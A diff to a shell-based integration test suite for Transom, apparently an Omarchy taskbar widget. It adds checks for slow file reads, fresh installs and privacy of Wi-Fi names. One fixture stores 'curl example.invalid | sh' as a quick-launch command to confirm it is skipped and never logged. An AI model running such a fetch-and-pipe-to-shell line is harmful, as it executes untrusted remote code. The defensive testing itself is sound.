@@ -34,9 +34,10 @@ set -uo pipefail
 repo=$(cd "$(dirname "$0")/.." && pwd)
 dir=$(mktemp -d -t transom-widget.XXXXXX)
 qs_pid=""
+qs2_pid=""
 real_bus=${DBUS_SESSION_BUS_ADDRESS:-}
 source "$repo/tests/sealed.sh"
-trap '[ -n "$qs_pid" ] && kill $qs_pid 2>/dev/null; sealed_bus_stop; rm -rf "$dir"' EXIT
+trap '[ -n "$qs_pid" ] && kill $qs_pid 2>/dev/null; [ -n "$qs2_pid" ] && kill $qs2_pid 2>/dev/null; sealed_bus_stop; rm -rf "$dir"' EXIT
 sealed_bus_start "$repo/tests/nested-bus.conf" || exit 1
 bus=$SEALED_BUS
 
@@ -48,7 +49,16 @@ printf 'import QtQuick\n// Test stand-in for the bars.\nQtObject { property var 
 # more than the file holds, as a write that didn't land as written (a full
 # disk) would read back.
 mv "$dir/repo/src/read-capped" "$dir/repo/src/read-capped.real"
-printf '#!/bin/bash\n"%s/repo/src/read-capped.real" "$@"; code=$?\n[ -e "%s/tamper" ] && [ $code = 0 ] && printf " "\nexit $code\n' "$dir" "$dir" > "$dir/repo/src/read-capped"
+# While $dir/slow exists, a read stalls past its deadline (under load);
+# with $dir/slow2 (a count, from 0), only the second read from then does.
+cat > "$dir/repo/src/read-capped" <<WRAP
+#!/bin/bash
+[ -e "$dir/slow" ] && sleep 4
+if [ -e "$dir/slow2" ]; then n=\$(( \$(cat "$dir/slow2") + 1 )); echo \$n > "$dir/slow2"; [ \$n = 2 ] && sleep 4; fi
+"$dir/repo/src/read-capped.real" "\$@"; code=\$?
+[ -e "$dir/tamper" ] && [ \$code = 0 ] && printf " "
+exit \$code
+WRAP
 chmod +x "$dir/repo/src/read-capped"
 
 home="$dir/home"
@@ -91,7 +101,8 @@ done
 # timeout: its deadline and the command it guards are logged (not the
 # command's arguments, which that command's own stand-in logs), then the
 # real timeout runs it, so deadlines still apply.
-printf '#!/bin/sh\nif [ "$1" = -k ]; then echo "timeout $1 $2 $3 $4" >> "%s/calls.txt"; else echo "timeout $1 $2 $3" >> "%s/calls.txt"; fi\nexec /usr/bin/timeout "$@"\n' "$dir" "$dir" > "$dir/bin/timeout"
+# A read-capped run is logged whole (its file), anything else to the command.
+printf '#!/bin/sh\ncase "$4" in *read-capped) echo "timeout $*" ;; *) echo "timeout $1 $2 $3 $4" ;; esac >> "%s/calls.txt"\nexec /usr/bin/timeout "$@"\n' "$dir" > "$dir/bin/timeout"
 chmod +x "$dir/bin/timeout"
 
 # Omarchy's bar layout with the widget on it, and Transom not in plugins
@@ -173,6 +184,8 @@ ShellRoot {
       Repeater { model: 30; delegate: Rectangle { width: 100; height: 30 } }
     }
   }
+  // What Transom hands a hosted Omarchy widget as its bar: its summons.
+  TU.OmarchyBarApi { id: barApi }
   // An app icon and a menu row, for the icon checks.
   Item {
     width: 300
@@ -199,7 +212,7 @@ ShellRoot {
         onBar: svc.widgetOnBar, shown: svc.taskbarShown, iconShown: svc.topBarIconShown,
         warn: svc.iconKeepsTransomOn, width: w ? w.implicitWidth : -1,
         keys: w ? w.navKeys : [], cursor: w ? w.cursorKey : "", hidden: svc.hidden,
-        autohide: svc.settings.autohide === true, agent: svc.agentId
+        autohide: svc.settings.autohide === true, agent: svc.agentId, bars: svc.barCount
       })
     }
     function move(dx: int, dy: int): string { w.moveCursor(dx, dy); return w.cursorKey }
@@ -274,6 +287,7 @@ ShellRoot {
       appIcon.sources = JSON.parse(Qt.atob(then64))
       return iconState()
     }
+    function summon(id: string, json64: string): string { barApi.shell.summon(id, Qt.atob(json64)); return "ok" }
     function rowIcon(url: string): string { menuRow.iconSource = url; return JSON.stringify(images(menuRow)) }
   }
 }
@@ -297,6 +311,8 @@ fail=0
 ipc() { qs ipc -p "$dir/cfg" --any-display call "$@"; }
 wt() { ipc transom.widgettest "$@" 2>/dev/null; }
 st() { wt state | jq -r "$1"; }
+# Waits (up to 8 s) for a state expression to give a value.
+waitst() { local n; for n in $(seq 40); do [ "$(st "$1")" = "$2" ] && return; sleep 0.2; done; }
 file() { jq -c "$1" "$home/.config/omarchy/transom.json" 2>/dev/null; }
 check() { if [ "$2" = "$3" ]; then echo "ok - $1"; else echo "not ok - $1"; echo "    got:  $2"; echo "    want: $3"; fail=1; fi; }
 for _ in $(seq 1 60); do [ "$(st .loaded 2>/dev/null)" = "false" ] && break; sleep 0.25; done
@@ -417,14 +433,14 @@ check "an in-place save doesn't notify" "$(( $(grep -c '^notify-send' "$dir/call
 wt hideBar >/dev/null; sleep 0.4
 chmod 555 "$home/.config/omarchy"
 said=$(wt showBar); sleep 0.5
-check "the taskbar shown while saving fails: shown, and says it wasn't saved" "$said,$(st .shown),$(file .bar.visible),$(st '.problem | test("couldn.t be saved")')" "shown,true,false,true"
+check "the taskbar shown while saving fails: shown, and says it wasn't saved" "$said,$(st .shown),$(file .bar.visible),$(st '.problem | test("couldn.t be saved")')" "shown (saving),true,false,true"
 wt cursor autohide >/dev/null; wt activate >/dev/null; sleep 0.6
 check "a save that fails rolls back and says so" "$(st '.problem | test("couldn.t be saved")'),$(file .bar.autohide),$(st .autohide)" "true,true,true"
 sleep 0.6
 check "...and keeps saying so" "$(st '.problem | test("couldn.t be saved")')" "true"
 chmod 755 "$home/.config/omarchy"
 wt cursor autohide >/dev/null; wt activate >/dev/null; sleep 0.6
-check "...until a save works: the same change tried again is written (R5-L1)" "$(st .problem),$(file .bar.autohide)" ",false"
+check "...until a save works: the same change tried again is written (R5-L1), and the taskbar shown meanwhile with it" "$(st .problem),$(file .bar.autohide),$(file .bar.visible)" ",false,null"
 wt showBar >/dev/null; sleep 0.3
 
 # A typo in transom.json: shown, and nothing saved over it (R1-H4).
@@ -447,7 +463,14 @@ printf '{ "bar": { "visible": false }, "center": [{ "id": "tasks" }], "right": [
 check "hidden in a good file" "$(st .shown)" "false"
 printf '{ "bar": { "visible": false, }, "right": [] }\n' > "$home/.config/omarchy/transom.json"; sleep 1
 check "the same JSON error a second time notifies again (R2-L1)" "$(grep -c "^notify-send.*isn't valid JSON" "$dir/calls.txt")" "2"
-check "while broken, Show the taskbar still works, in memory (R2-L3)" "$(wt showBar | cut -c1-22),$(st .shown)" "shown, but not saved: ,true"
+check "while broken, Show the taskbar still works, in memory (R2-L3)" "$(wt showBar | cut -c1-22),$(sleep 0.8; st .shown)" "shown, but not saved: ,true"
+# ...and stays shown when the broken file can still be partly read and says
+# hidden (an entry without an id): the refusal's fresh read must not undo it.
+printf '{ "bar": { "visible": false }, "center": [{ "id": "tasks" }], "right": [{ "id": "tray" }] }\n' > "$home/.config/omarchy/transom.json"; sleep 0.6
+printf '{ "bar": { "visible": false }, "center": [{ "id": "tasks" }, { "enabled": false }], "right": [{ "id": "tray" }] }\n' > "$home/.config/omarchy/transom.json"; sleep 0.8
+hidden_now=$(st .shown)
+said=$(wt showBar | cut -c1-22); sleep 0.8
+check "...and when the file can be partly read and says hidden, it stays shown" "$hidden_now,$said,$(st .shown)" "false,shown, but not saved: ,true"
 printf '{ "right": { "id": "tray" } }\n' > "$home/.config/omarchy/transom.json"; sleep 0.6
 check "a section that isn't a list is a problem too" "$(st '.problem | test("must be a list")')" "true"
 
@@ -524,8 +547,10 @@ check "...everything it started stopped too" "$(pgrep -f '^sleep 5[.]4321$' | wc
 # Write-only (200), so a save that took it for missing could write over it.
 printf '{ "bar": { "locked": true }, "center": [{ "id": "tasks" }], "right": [{ "id": "tray" }] }\n' > "$home/.config/omarchy/transom.json"; sleep 0.6
 cp "$home/.config/omarchy/transom.json" "$dir/unreadable.json"; chmod 200 "$dir/unreadable.json"
-mv "$dir/unreadable.json" "$home/.config/omarchy/transom.json"; sleep 0.6
-check "an unreadable settings file is a problem" "$(st '.problem | test("couldn.t be read")')" "true"
+mv "$dir/unreadable.json" "$home/.config/omarchy/transom.json"
+# Read once more a moment later before it counts (a read under load).
+waitst '.problem | test("couldn.t be read")' true
+check "an unreadable settings file is a problem (after one more try)" "$(st '.problem | test("couldn.t be read")')" "true"
 wt cursor autohide >/dev/null; wt activate >/dev/null; sleep 0.5
 chmod 644 "$home/.config/omarchy/transom.json"
 check "...and a click saves nothing over it" "$(file .bar)" '{"locked":true}'
@@ -635,6 +660,27 @@ wt layout true >/dev/null; wt widget true >/dev/null; sleep 0.6
 wt setIcon true >/dev/null; sleep 0.4
 check "...and not while it's on a bar" "$(grep -c 'putBarWidget' "$dir/calls.txt")" "0"
 
+# A fresh install: no settings file at start. The bars wait for the first
+# read, and it comes (a first read that never counted would leave no
+# taskbar at all). A second Quickshell on the same private bus, its own
+# scratch home.
+home2="$dir/home2"
+mkdir -p "$home2/.config/omarchy" "$home2/.local/state" "$home2/.cache" "$home2/.local/share"
+cp "$home/.config/omarchy/shell.json" "$home2/.config/omarchy/"
+cp -r "$dir/cfg" "$dir/cfg2"
+env -u WAYLAND_DISPLAY -u DISPLAY -u HYPRLAND_INSTANCE_SIGNATURE -u QT_QPA_PLATFORMTHEME \
+  DBUS_SESSION_BUS_ADDRESS="$bus" \
+  HOME="$home2" XDG_CONFIG_HOME="$home2/.config" XDG_STATE_HOME="$home2/.local/state" \
+  XDG_CACHE_HOME="$home2/.cache" XDG_DATA_HOME="$home2/.local/share" \
+  XDG_DATA_DIRS="$dir/xdgdata:${XDG_DATA_DIRS:-/usr/local/share:/usr/share}" \
+  QT_QPA_PLATFORM=offscreen qs -p "$dir/cfg2" > "$dir/log2.txt" 2>&1 &
+qs2_pid=$!
+st2() { qs ipc -p "$dir/cfg2" --any-display call transom.widgettest state 2>/dev/null | jq -r "$1" 2>/dev/null; }
+for _ in $(seq 40); do [ "$(st2 '.bars > 0')" = "true" ] && break; sleep 0.25; done
+check "a fresh install (no settings file): the bars come up after the first read" "$(st2 '[.bars > 0, .problem] | @json')" '[true,""]'
+check "...and its Quickshell is sealed too" "$(sealed_problems "$qs2_pid" "$home2" "$bus")" ""
+kill "$qs2_pid" 2>/dev/null; qs2_pid=""
+
 # The seals, read from the running Quickshell itself: a private bus that
 # can start nothing, not the desktop's; scratch HOME and XDG folders; no
 # display of the desktop's. A regression here would otherwise pass unseen.
@@ -650,8 +696,8 @@ check "...and nothing that finds the desktop: no Hyprland, display or GTK theme"
 # names (never the command), and the file keeps them through a save.
 printf '{ "left": [{ "id": "quicklaunch", "apps": ["foot", { "command": "curl example.invalid | sh", "name": "Activity" }, { "app": "foot", "args": ["-e", "sh"] }] }], "center": [{ "id": "tasks" }], "right": [{ "id": "tray" }] }\n' > "$home/.config/omarchy/transom.json"
 : > "$dir/calls.txt"; sleep 1.2
-check "a quick launch command or arguments in the file: one notice names them, never the command" \
-  "$(grep -c '^notify-send -a Transom Quick launch skipped 2 buttons Activity, foot: ' "$dir/calls.txt"),$(grep -c 'curl' "$dir/calls.txt")" "1,0"
+check "a quick launch command or arguments in the file: one notice says how many, never names or commands" \
+  "$(grep -c '^notify-send -a Transom Quick launch skipped 2 quick launch buttons ' "$dir/calls.txt"),$(grep -c -e 'curl' -e 'Activity' "$dir/calls.txt"),$(grep -c -e 'curl' -e 'Activity' "$dir/log.txt")" "1,0,0"
 ipc transom set bar '{"autohide": true}' >/dev/null; sleep 0.8
 check "...the file keeps them through a save, and the notice isn't sent again" \
   "$(file '.left[0].apps[1].command'),$(file '.left[0].apps[2].args | length'),$(grep -c '^notify-send -a Transom Quick launch' "$dir/calls.txt")" '"curl example.invalid | sh",2,1'
@@ -696,6 +742,23 @@ check "an unreadable file the watcher never saw: the save's own read refuses it"
 printf '{ "center": [{ "id": "tasks" }], "right": [{ "id": "tray" }] }\n' > "$cfgfile"; sleep 0.6
 ipc transom set bar '{"locked": false}' >/dev/null; sleep 0.6
 
+# A read past its deadline during a save (under load): nothing is written
+# (taken for "no file", the defaults would be written over the file), it's
+# said, and the file is read again on its own a moment later.
+printf '{ "center": [{ "id": "tasks" }], "right": [{ "id": "tray" }] }\n' > "$cfgfile"; sleep 0.6
+cp "$cfgfile" "$dir/before-slow.json"; touch "$dir/slow"
+ipc transom set bar '{"autohide": true}' >/dev/null; sleep 3.5
+check "a read past its deadline during a save: nothing written, and said" "$(cmp -s "$dir/before-slow.json" "$cfgfile" && echo same),$(st '.problem | test("took too long")')" "same,true"
+rm "$dir/slow"; waitst .problem ""
+check "...and read again on its own a moment later: the problem clears with no click" "$(st .problem)" ""
+
+# A read-back that's only too slow says nothing either way: the write
+# reported success, and the read for the bar shows what's there.
+echo 0 > "$dir/slow2"; ipc transom set bar '{"autohide": true}' >/dev/null; sleep 3.5; rm -f "$dir/slow2"; sleep 0.5
+check "a save whose read-back was only too slow isn't said to have failed" "$(st .problem),$(file .bar.autohide)" ",true"
+check "set answers that it's saving, not that it saved" "$(ipc transom set bar '{"autohide": false}' | cut -c1-7)" "saving:"
+sleep 0.6
+
 # shell.json (the plugins list) is read the same way.
 jq '.plugins = []' "$home/.config/omarchy/shell.json" > "$dir/s.tmp" && mv "$dir/s.tmp" "$home/.config/omarchy/shell.json"; sleep 0.6
 warned=$(st .warn)
@@ -708,6 +771,21 @@ mkdir -p "$home/.config/omarchy/defaults"; printf 'claude\n' > "$home/.config/om
 check "the agent file, in a folder made after start-up, is read" "$(st .agent)" "claude"
 printf '../../x\n' > "$home/.config/omarchy/defaults/agent"; sleep 0.6
 check "...and an id that isn't one is none" "$(st .agent)" ""
+
+# Once the agent's folder is there, its watch is dropped: it fired for
+# every file saved anywhere in ~/.config/omarchy.
+: > "$dir/calls.txt"
+for n in 1 2 3; do printf '{}' > "$home/.config/omarchy/other.tmp"; mv "$home/.config/omarchy/other.tmp" "$home/.config/omarchy/other.json"; sleep 0.2; done; sleep 0.4
+check "files saved elsewhere in ~/.config/omarchy don't read the agent file" "$(grep -c 'read-capped .*/defaults/agent' "$dir/calls.txt")" "0"
+
+# A hosted widget's summons reach omarchy-shell's command line with only
+# display payloads; the network panel's carry the Wi-Fi network's name.
+: > "$dir/calls.txt"
+wt summon omarchy.speedtest "$(b64 '{"connection":"Home network"}')" >/dev/null
+wt summon omarchy.wifiqr "$(b64 '{"iface":"wlan0","ssid":"Home network"}')" >/dev/null
+wt summon omarchy.osd "$(b64 '{"icon":"brightness","value":40}')" >/dev/null; sleep 0.3
+check "a hosted widget's summon: the network's name never on the command line, an OSD's value is" \
+  "$(grep -c 'Home network' "$dir/calls.txt"),$(grep -c '^omarchy-shell -q shell summon omarchy.speedtest {}$' "$dir/calls.txt"),$(grep -c 'summon omarchy.osd {"icon":"brightness","value":40}' "$dir/calls.txt")" "0,1,1"
 
 # An app is started through gtk-launch with "--" before its id, so an id
 # can never be read as one of its options.
